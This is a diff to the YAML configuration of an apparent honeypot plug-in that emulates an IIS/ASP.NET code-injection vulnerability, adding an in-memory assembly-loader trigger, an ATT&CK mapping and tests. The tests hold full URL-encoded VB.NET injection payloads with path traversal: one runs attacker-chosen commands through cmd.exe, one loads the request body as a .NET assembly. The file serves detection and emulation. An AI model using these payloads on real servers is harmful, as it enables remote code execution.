@@ -2,7 +2,9 @@
 # Requests are matched on TrustedSec's signs (three-dot segments, WinSxS aspnet_webadmin, encoded
 # Unicode quotes or line separators). The sandboxed engine reads the injected VB.NET and emulates
 # its effects: headers, Response.Write, commands through the Windows shell emulator, file writes
-# into the session overlay. Nothing is compiled or run.
+# into the session overlay. Nothing is compiled or run. A request body (any method, 4 MiB at most)
+# is hashed and inspected in the sandbox; Assembly.Load of it answers as .NET does (a .NET assembly
+# loads and its code does not run, anything else fails with the 500 page): nemesiis.loader.
 # GATED: replies are hand-made, not lab recordings (plan: "not enabled until responses are recorded
 # from a lab install"). Do not add this plug-in to a persona until they are.
 name: iis-nemesiis
@@ -16,6 +18,7 @@ stage_map:
   nemesiis.command: 2
   nemesiis.discover: 3
   nemesiis.lateral: 4
+  nemesiis.loader: 2
 # MITRE ATT&CK techniques each trigger shows (attack.go); a trigger left out shows none. A request
 # fires only its highest trigger, so each lists the techniques of the lower ones it implies.
 attack:
@@ -23,6 +26,7 @@ attack:
   nemesiis.command: [T1190, T1059.003]
   nemesiis.discover: [T1190] # recon, config reads, credential dumps: the active-directory plug-in names the domain ones
   nemesiis.lateral: [T1190, T1021, T1078] # net use, winrs, runas, tickets passed
+  nemesiis.loader: [T1190, T1620] # Assembly.Load of the body or of decoded bytes
 modules:
   - name: nemesiis
     cve: CVE-2026-142748
@@ -56,6 +60,10 @@ tests:
     steps:
       - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Dim%20p%20As%20New%20Process%E2%80%A8p.StartInfo.FileName=%22cmd.exe%22%E2%80%A8p.StartInfo.Arguments=%22/c%20%22%26Request(%22c%22)%E2%80%A8p.StartInfo.UseShellExecute=False%E2%80%A8p.StartInfo.RedirectStandardOutput=True%E2%80%A8p.Start%E2%80%A8Response.Write(p.StandardOutput.ReadToEnd)%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx", form: {c: hostname}}
         expect: {status: 200, body_equals: "BWP-WEB01\r\n", stage: 2}
+  - name: the observed loader with no body fails to load it, as .NET does
+    steps:
+      - request: {path: "/(S(ab12cd34ef56gh78))/x%E2%80%9C%E2%80%A8Dim%20t=HttpContext.Current%E2%80%A8t.Items(0)=t.Request.BinaryRead(t.Request.ContentLength)%E2%80%A8System.Reflection.Assembly.Load(t.Items(0)).CreateInstance(%22D%22)%E2%80%A8t.Response.End%E2%80%A8'/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx"}
+        expect: {status: 500, stage: 2}
   - name: signs without a breakout are only a probe
     steps:
       - request: {path: "/(S(ab12cd34ef56gh78))/.../.../.../.../.../.../.../.../Windows/WinSxS/amd64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15713.0_none_a5d8238806c983c2/default.aspx"}
